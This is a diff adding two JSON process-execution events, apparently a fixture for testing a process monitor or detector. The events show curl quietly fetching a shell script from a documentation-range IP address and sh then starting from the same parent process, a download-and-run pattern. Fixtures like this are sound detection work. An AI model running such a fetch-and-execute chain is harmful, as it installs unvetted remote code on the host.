@@ -1,0 +1,2 @@
+{"Kind":"exec","Pid":103,"Ppid":90,"Uid":1000,"Comm":"curl","Filename":"/usr/bin/curl","Args":["curl","-s","http://203.0.113.9/a.sh"],"TsNs":1000000000}
+{"Kind":"exec","Pid":104,"Ppid":90,"Uid":1000,"Comm":"sh","Filename":"/usr/bin/sh","Args":["sh"],"TsNs":1100000000}
